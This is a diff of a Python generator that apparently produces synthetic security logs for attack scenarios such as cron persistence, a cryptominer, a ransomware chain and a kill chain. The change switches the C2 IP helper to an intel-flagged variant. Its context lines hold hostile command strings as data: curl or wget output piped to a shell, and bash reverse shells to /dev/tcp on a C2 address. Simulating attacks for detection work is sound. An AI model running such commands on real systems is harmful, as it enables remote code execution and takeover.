@@ -2132,7 +2132,7 @@ def _t_cron_persistence(config, ctx):
     seq.gap(10, 60)
     _ssh_close(seq, user, src, pid, port, sid)
     seq.gap(20, 70)
-    c2 = rare_external_ip()
+    c2 = rare_external_ip(intel=True)
     drop = random.choice(_DROPPERS)
     cmd = random.choice((
         f"/bin/bash -c 'curl -fsSL http://{c2}:8080/u.sh | bash' >/dev/null 2>&1",
@@ -2719,7 +2719,7 @@ def _t_cryptominer(config, ctx):
     detail that survives a rename. Not tied to any person's session."""
     hosts = _hosts_by_role(config, "app", "ci", "web", "scm") or _hosts(config)
     seq = _Seq(random.choice(hosts))
-    c2 = rare_external_ip()
+    c2 = rare_external_ip(intel=True)
     path = random.choice(("ldr.sh", "cr.sh", "x86_64", "init.sh"))
     job = f"(curl -fsSL http://{c2}/{path}||wget -q -O- http://{c2}/{path})|sh"
     _cron_run(seq, job)
@@ -3097,7 +3097,7 @@ def _t_linux_ransomware_chain(config, ctx):
         seq.gap(0.2, 1)
         _sudo_end(seq)
     seq.gap(10, 60)
-    c2 = rare_external_ip()
+    c2 = rare_external_ip(intel=True)
     _cron_run(seq, f"/bin/bash -c 'bash -i >& /dev/tcp/{c2}/443 0>&1'", user=user)
     _pub_ext_flow(seq, c2, 443, "ssl", random.randint(2000, 40000), random.randint(2000, 90000),
                   random.randint(120, 1800))
@@ -3132,7 +3132,7 @@ def _t_linux_fileless_implant(config, ctx):
     mexe = f"{tmp}/{name.strip('[]').split('/')[0]}"
     _audit_syscall(seq, 59, auid, ses, name, mexe, key="implant")
     _audit_syscall(seq, 41, auid, ses, name, mexe, key="implant")
-    c2 = rare_external_ip()
+    c2 = rare_external_ip(intel=True)
     _pub_ext_flow(seq, c2, 443, "ssl", random.randint(1000, 8000), random.randint(1000, 20000),
                   random.randint(60, 600))
     seq.gap(5, 30)
@@ -3206,7 +3206,7 @@ def _t_linux_c2_crossfeed(config, ctx):
         except Exception:
             _td = None
     dom = (_td.threat_domain() if _td else None) or f"c2-{random.randint(0, 0xffffff):06x}.top"
-    c2ip = rare_external_ip()
+    c2ip = rare_external_ip(intel=True)
     seq.hook(lambda ts: xfeed_publish("dns_c2_lookup", {"client_ip": h["ip"], "domain": dom}))
     seq.gap(1, 5)
     _cron_run(seq, f"/bin/bash -c 'bash -i >& /dev/tcp/{c2ip}/443 0>&1'", user=user)
@@ -3339,7 +3339,7 @@ def _t_linux_killchain(config, ctx):
     pid2, port2 = _pid(), _port()
     sid1 = _ssh_open(b, partner, host0["ip"], "password", pid2, port2)
     b.gap(5, 40)
-    c2 = rare_external_ip()
+    c2 = rare_external_ip(intel=True)
     # 3. user-crontab persistence with a reverse shell, then a miner loader
     cpid = _pid()
     for verb in ("BEGIN EDIT", "REPLACE", "END EDIT"):
